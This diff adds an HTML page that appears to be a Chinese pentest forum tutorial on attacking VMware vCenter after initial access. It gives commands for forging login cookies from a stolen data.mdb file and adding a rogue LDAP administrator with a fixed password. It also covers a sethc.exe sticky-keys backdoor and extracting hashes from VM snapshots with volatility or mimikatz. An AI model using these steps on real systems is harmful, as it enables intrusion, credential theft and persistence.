@@ -1,0 +1,234 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>vcenter实战利用方式总结</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>vcenter实战利用方式总结</h1>
+
+<div class="meta">
+
+作者：背包客
+
+<br>
+
+发布时间：2023-07-08 18:49:39
+
+<br>
+
+浏览：11427
+
+&nbsp;&nbsp;
+
+评论：12
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">vcenter实战利用方式总结</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2023-07-08 18:49:39</span>
+<span class="meta_comments"><a href="articles-69814.html#comments">12</a></span>
+                        <span class="meta_author"><a href="members-profile-15929.html" title="背包客" rel="author" class="article-meta-data"><i class="fa fa-user"></i>背包客</a></span>
+                        <span class="meta_eyes">11427</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="markdown-body"><h2>0x00 vcenter简介</h2>
+<p>esxi相当于vmware workstation，可以在上面开虚拟机，esxi也有单独的网页可以管理里面的虚拟机。vcenter相当于一个vmware workstation集群的管理工具，在vcenter中可以看见所有的esxi中的虚拟机。其中vcenter自己的认证信息是放在ldap中的，esxi的账号密码以及虚拟机等信息是存放在PostgreSQL中的，Postgre的配置文件位置如下。</p>
+<pre><code>linux:
+
+/etc/vmware-vpx/vcdb.properties
+
+windows:
+
+C:\programdata\VMware\vCenterServer\cfg\vmware-vpx\vcdb.properties</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2307/2307081823fbf1cacc8624180b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2307/2307081823fbf1cacc8624180b.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h2>0x01 获取vcenter服务权限</h2>
+<p>这一步可以分为cve获取vcenter权限和通过管理员pc上保存的账号密码获取vcenter的权限，如果是通过管理员pc获取的vcenter权限就可以直接登录了。但如果是cve获取的vcenter权限一般情况都是vcenter服务器的权限，不是vcenter的权限。如果要通过vcenter服务器获取vcenter的权限可以通过cookie，或者添加账号的方式获取vcenter权限。</p>
+<h3>1. 使用cookie获取vcenter服务权限</h3>
+<p>下载服务器中的mdb文件，然后使用 <a href="https://github.com/horizon3ai/vcenter_saml_login" target="_blank">https://github.com/horizon3ai/vcenter_saml_login</a> 获取cookie</p>
+<pre><code>mdb位置：
+
+Linux：/storage/db/vmware-vmdir/data.mdb
+
+windows：C:\ProgramData\VMware\vCenterServer\data\vmdird\data.mdb</code></pre>
+<p>kali使用脚本时会会出错，使用以下命令安装依赖：</p>
+<pre><code>apt-get install build-essential python3-dev python2.7-dev libldap2-dev libsasl2-dev slapd ldap-utils tox lcov valgrind</code></pre>
+<p>因为该脚本需要和vcenter交互，所以如果vcenter在内网则需要使用proxycahins代理该脚本。</p>
+<pre><code>获取cookie：
+
+python3 vcenter_saml_login.py -p data.mdb -t [vcenter ip]</code></pre>
+<p>获取vcenter的cookie后可以在chrome的Application中编辑cookie，然后刷新就能成功登录了。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2307/23070818238fd171e2f0e7da39.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2307/23070818238fd171e2f0e7da39.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h3>2. 通过添加账号的方式获取vcenter权限</h3>
+<p>获取ldap的账号密码</p>
+<pre><code>linux列ldap信息：
+/opt/likewise/bin/lwregshell list_values '[HKEY_THIS_MACHINE\services\vmdir]'
+
+windows列ldap信息: 
+reg query '\\HKEY_THIS_MACHINE\\services\\vmdir'
+reg query "HKLM\SYSTEM\CurrentControlSet\services\VMwareDirectoryService" /v
+dcAccountDN</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2307/230708182386f481427d4e535f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2307/230708182386f481427d4e535f.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>dcAccountDN和dcAccountPassword分别为ldap的连接账号密码。可使用ldap连接工具或ldap命令来实现添加用户，删除用户等操作。添加vcenter用户和添加windows用户一样，需要先添加用户再将用户添加到管理员组。</p>
+<p>添加用户前需要先创建两个文件。</p>
+<p><strong>adduser.ldif</strong></p>
+<pre><code>dn: CN=vcenterAccount,CN=Users,DC=vsphere,dc=local
+userPrincipalName: <a href="/cdn-cgi/l/email-protection" class="__cf_email__" data-cfemail="770114121903120536141418021903370104071f120512591b1814161b">[email&nbsp;protected]</a>
+sAMAccountName: vcenterAccount
+cn: vcenterAccount
+objectClass: top
+objectClass: person
+objectClass: organizationalPerson
+objectClass: user
+userPassword: G%2kX@PjYn%Jy$Nb</code></pre>
+<p><strong>addadmin.ldif</strong></p>
+<pre><code>dn: cn=Administrators,cn=Builtin,dc=vsphere,dc=local
+changetype: modify
+add: member
+member: CN=vcenterAccount,CN=Users,DC=vsphere,dc=local</code></pre>
+<p><strong>使用命令行操作：</strong></p>
+<pre><code>添加用户：
+ldapadd -x -h [ldap ip] -D '[dcAccountDN]' -w '[dcAccountPassword]' -f adduser.ldif
+添加管理员：
+ldapadd -x -h [ldap ip] -D '[dcAccountDN]' -w '[dcAccountPassword]' -f addadmin.ldif</code></pre>
+<p><strong>使用工具操作添加用户(ladp admin)：</strong></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2307/2307081823e020bc8e77a7cf8e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2307/2307081823e020bc8e77a7cf8e.png" class="size-full visible animated" width="480px"></a></div>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2307/2307081823da055aa552468a8c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2307/2307081823da055aa552468a8c.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>将前面的adduser.ldif，addadmin.ldif导入进去即可。使用其他工具的时候可能会出现问题，建议使用同款工具。所有用户可以在dc=local/dc=vsphere/cn=users中看见，当然也可以右击直接删除。管理员可以在dc=local/dc=vsphere/cn=Builtin/cn=Administrators中的member字段中看见。</p>
+<h2>0x02 利用vcenter进入系统</h2>
+<h3>1. windows系统</h3>
+<p>要进入windows主要有两种方法，第一是使用pe结合shift后门进入系统，缺点是需要重启系统。第二是使用快照，从快照中获取到lsass进程，然后找到hash再登录主机。</p>
+<ul>
+<li>pe结合shift</li>
+</ul>
+<p>先把pe文件上传到vcenter中。然后在CD/DVD驱动器中选择刚刚上传的pe。最后在虚拟机选项中的引导选项勾选强制进入bios，保存后即可打开虚拟机电源。
+</p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2307/23070818232ba4ef3cbc2a54c1.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2307/23070818232ba4ef3cbc2a54c1.png" class="size-full visible animated" width="480px"></a></div>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2307/23070818238966d1e2b5f42d7d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2307/23070818238966d1e2b5f42d7d.png" class="size-full visible animated" width="480px"></a></div>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2307/23070818232f201c8fbd708838.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2307/23070818232f201c8fbd708838.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>进入bios后在boot中按-+调整顺序，将CD-ROM Drive设置为第一启动项，最好按F10保存即可进入pe。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2307/2307081823dbc59b0c4833fbd0.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2307/2307081823dbc59b0c4833fbd0.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>进入PE后在windows/system32中将sethc.exe改为sethc.bak，再复制一个cmd并重命名为sethc.exe，然后重新勾选强制进入bios，重启后将CD-ROM Drive改回去，然后按五次shift就可以弹出cmd了。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2307/2307081823f214023b36ed68eb.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2307/2307081823f214023b36ed68eb.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2307/23070818248f80ede6721b2a9c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2307/23070818248f80ede6721b2a9c.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>同样的操作，也可以直接把马放在pe里面，然后复制进主机里面。都进PE了操作可以很多。</p>
+<ul>
+<li>快找获取hash</li>
+</ul>
+<p>给对应的虚拟机打上快照，然后将快照文件下载回来，快照文件的后缀是vmem。需要注意的是虚拟机内存有多大，快照就有多大，所以有点难受。可以通过web查看虚拟机文件夹的形式下载vmem文件和vmsn文件。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2307/23070818261f463b36a468ae75.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2307/23070818261f463b36a468ae75.png" class="size-full visible animated" width="480px"></a></div>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2307/2307081826c5f91d091c7f4754.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2307/2307081826c5f91d091c7f4754.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>拿到文件之后用vmss2core将文件转换为dmp文件。</p>
+<pre><code>vmss2core -W xxx.vmem xxx.vmsn //虚拟机小于windows2012
+
+vmss2core -W8 xxx.vmem xxx.vmsn //大于等于2012</code></pre>
+<p>然后使用<a href="https://github.com/volatilityfoundation/volatility3" target="_blank">https://github.com/volatilityfoundation/volatility3</a>提取hash，或者安装mimikatz插件直接提取明文。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2307/230708182618fe861863bec7c6.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2307/230708182618fe861863bec7c6.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<ul>
+<li>其他方式</li>
+</ul>
+<p>将快照文件下载到内网中已经使用获取到权限的主机上，再把工具丢上去提取密码。</p>
+<p>将虚拟机克隆，然后使用pe进入克隆的虚拟机中操作。</p>
+<p><strong>重点</strong></p>
+<p>每种方式都有利弊</p>
+<p>第一种直接进pe需要重启，容易把服务搞坏；第二种如果文件太大，代理不稳就很难实现；最后两种实用性稍微高一点。</p>
+<h3>2. Linux系统</h3>
+<p>Linux基本也就是克隆然后把克隆的机器重启，然后参考Linux忘记密码的操作进入bash然后查看shadow再把hash放到cmd5上看看能不能破解出来。解不出来可以翻翻文件什么的，从其他服务看看嫩不能进去。Linux中内存看不见密码，内存中的信息可以参考volatility。</p></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-15929.html"><span>背包客</span></a><span class="posts">2篇文章</span><span class="posts">2篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
